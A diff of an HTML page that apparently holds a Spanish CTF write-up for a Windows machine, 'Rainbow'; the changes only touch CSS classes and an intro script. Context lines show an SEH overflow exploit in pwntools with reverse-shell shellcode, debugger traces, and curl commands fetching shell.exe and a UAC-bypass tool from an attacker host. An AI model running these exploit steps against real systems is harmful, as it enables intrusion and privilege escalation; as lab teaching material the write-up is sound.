@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -222,7 +221,7 @@ ftp></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ejecutar el binario se nos muestra que se ha iniciado un servidor en algún puerto.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\user\Desktop> </span><span class="am">.\rainbow.exe</span><span class="p">
 Starting Rainbow Server...!</span>
 </code></pre></div></div><br>
@@ -302,7 +301,7 @@ Name                 Value
 </code></pre></div></div><br>
 
 <p class="plain-text">Si miramos desde el debugger el programa corrompe pero no tenemos el control del registro de <code class="language-plaintext highlighter-rouge">eip</code>, sin embargo si sobrescribimos los valores de la estructura <code class="language-plaintext highlighter-rouge">SEH</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (3fc8.38e8): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -321,7 +320,7 @@ Invalid exception stack at 41414141</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En lugar de <code class="language-plaintext highlighter-rouge">A's</code> enviaremos un patrón con <code class="language-plaintext highlighter-rouge">cyclic</code> para buscar el offset para llegar a sobrescribir la estructura con valores que son parte de la cadena creada con <code class="language-plaintext highlighter-rouge">cyclic</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, p32, cyclic
 
@@ -335,7 +334,7 @@ shell.send(content)
 shell.interactive()</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (4394.38f8): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -363,7 +362,7 @@ Invalid exception stack at 67616170</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestro payload ahora enviará <code class="language-plaintext highlighter-rouge">660 A's</code> hasta antes de sobrescribir la estructura SEH, <code class="language-plaintext highlighter-rouge">4 B's</code> que serán el siguiente SEH y <code class="language-plaintext highlighter-rouge">4 C's</code> que serán el controlador, además de ello rellenamos con <code class="language-plaintext highlighter-rouge">D's</code> hasta llegar a <code class="language-plaintext highlighter-rouge">1000</code> bytes para mantener el exploit estable forzando que ocurra la excepción enviando una cantidad muy grande de bytes.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, p32
 
@@ -386,7 +385,7 @@ shell.interactive()</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al enviar el exploit el programa corrompe pero ahora controlamos la estructura SEH con el siguiente SEH con el valor <code class="language-plaintext highlighter-rouge">0x42424242</code> y el controlador con <code class="language-plaintext highlighter-rouge">0x43434343</code>, si continuamos al ejecutar la excepción eventualmente controlaremos el registro <code class="language-plaintext highlighter-rouge">eip</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (1734.1060): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -414,7 +413,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00010246
 </code></pre></div></div><br>
 
 <p class="plain-text">Algo a tener en cuenta es que cuando ocurre la excepción los valores del SEH se mueven al <code class="language-plaintext highlighter-rouge">stack</code> parecido a cuando se llama a una función, lo que nos interesa es que en la dirección <code class="language-plaintext highlighter-rouge">esp + 8</code> se encuentra el puntero hacia el siguiente SEH.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> dds esp L3
 00a8f310  77809dc2 ntdll!ExecuteHandler2+0x26
 00a8f314  00a8f410
@@ -453,11 +452,11 @@ POP;POP;RET Instructions
 </code></pre></div></div><br>
 
 <p class="plain-text">Cambiamos el valor del <code class="language-plaintext highlighter-rouge">seh</code> y al corromperse el programa ahora la excepción apunta al <code class="language-plaintext highlighter-rouge">pop; pop; ret;</code>, establecemos un breakpoint en el controlador de excepciones.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">seh</span><span class="o"> =</span><span class="p"> p32(</span><span class="mi">0x004091b7</span><span class="p">)</span><span class="c1"> # pop; pop; ret;</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (2c68.c58): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -478,7 +477,7 @@ Invalid exception stack at 42424242
 </code></pre></div></div><br>
 
 <p class="plain-text">Al llegar al breakpoint y ejecutar el <code class="language-plaintext highlighter-rouge">pop; pop; ret;</code> ejecutará el valor del <code class="language-plaintext highlighter-rouge">nseh</code> como opcode, en este caso el byte <code class="language-plaintext highlighter-rouge">0x42</code> se traduce a la instrucción <code class="language-plaintext highlighter-rouge">inc edx</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 Breakpoint 0 hit
 eax=00000000 ebx=00000000 ecx=004091b7 edx=77809de0 esi=00000000 edi=00000000
@@ -508,7 +507,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00000246
 </code></pre></div></div><br>
 
 <p class="plain-text">Tenemos un pequeño problema, como la dirección del <code class="language-plaintext highlighter-rouge">pop; pop; ret;</code> contiene un byte <code class="language-plaintext highlighter-rouge">00</code> lo que se escribe después de el controlador <code class="language-plaintext highlighter-rouge">seh</code> no lo vemos reflejado, las <code class="language-plaintext highlighter-rouge">D's</code> no se escribirán en memoria por lo que ahí no podemos escribir un shellcode.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> dds eip L8
 00acfbe8  42424242
 00acfbec  004091b7 Rainbow+0x91b7
@@ -534,7 +533,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00000246
 </code></pre></div></div><br>
 
 <p class="plain-text">Entonces nuestro exploit escribe <code class="language-plaintext highlighter-rouge">A's</code> hasta <code class="language-plaintext highlighter-rouge">5</code> bytes antes de llegar al offset, ahí escribimos el shellcode y luego la estructura, el controlador salta al siguiente <code class="language-plaintext highlighter-rouge">nseh</code> que hace un salto corto hacia el otro salto que salta al inicio del buffer enviado.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, p32, asm
 
@@ -559,7 +558,7 @@ shell.interactive()</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora al ejecutarlo el <code class="language-plaintext highlighter-rouge">nseh</code> tiene el valor del opcode, establecemos un breakpoint.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (770.2150): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -580,7 +579,7 @@ Invalid exception stack at 4141f9eb
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ejecutar el gadget de <code class="language-plaintext highlighter-rouge">pop; pop; ret;</code> ejecuta un salto corto de <code class="language-plaintext highlighter-rouge">5</code> bytes atrás.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 Breakpoint 1 hit
 eax=00000000 ebx=00000000 ecx=004091b7 edx=77809de0 esi=00000000 edi=00000000
@@ -604,7 +603,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00000246
 </code></pre></div></div><br>
 
 <p class="plain-text">Si ejecutamos ese salto corto ahora ejecuta otro salto que es hacia el inicio del shellcode, lo comprobamos mirando los bytes con <code class="language-plaintext highlighter-rouge">db</code>, un byte antes no hay <code class="language-plaintext highlighter-rouge">A's</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> p
 eax=00000000 ebx=00000000 ecx=004091b7 edx=77809de0 esi=00d0f410 edi=77809dc2
 eip=00d0fbe3 esp=00d0f31c ebp=00d0f330 iopl=0         nv up ei pl zr na pe nc
@@ -676,7 +675,7 @@ shellcode += b"\xad"</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestro exploit final inicia sobrescribiendo el shellcode y rellena con <code class="language-plaintext highlighter-rouge">A's</code> hasta antes de la estructura <code class="language-plaintext highlighter-rouge">SEH</code>, el controlador salta al <code class="language-plaintext highlighter-rouge">nseh</code> haciendo un short jump hacia otro short jump que salta al shellcode ejecutando de esa forma la reverse shell.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, p32, asm
 
@@ -762,7 +761,7 @@ C:\rainbow></span>
 <br><h3 class="post-title">Shell - system</h3><br>
 
 <p class="plain-text">El usuario <code class="language-plaintext highlighter-rouge">rainbow</code> como el que recibimos la shell es parte del grupo <code class="language-plaintext highlighter-rouge">Administrators</code> sin embargo al listar los privilegios tenemos muy pocos para ser un administrador.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\rainbow> </span><span class="am">net</span><span class="p"> user rainbow
 net user rainbow
 User name                    rainbow
@@ -834,7 +833,7 @@ lport => 4444
 </code></pre></div></div><br>
 
 <p class="plain-text">Descargamos los archivos y ejecutamos el <a href="https://github.com/Kudaes/Elevator">elevator</a> pasándole como comando a ejecutar el <code class="language-plaintext highlighter-rouge">shell.exe</code>, lo ejecutamos y esto debería ejecutarse bypasseando <code class="language-plaintext highlighter-rouge">UAC</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\ProgramData> </span><span class="am">curl</span><span class="p"> 10.8.0.100/shell.exe </span><span class="c1">-o</span><span class="p"> shell.exe
 
 C:\ProgramData> </span><span class="am">curl</span><span class="p"> 10.8.0.100/elevator.exe</span><span class="c1"> -o</span><span class="p"> elevator.exe
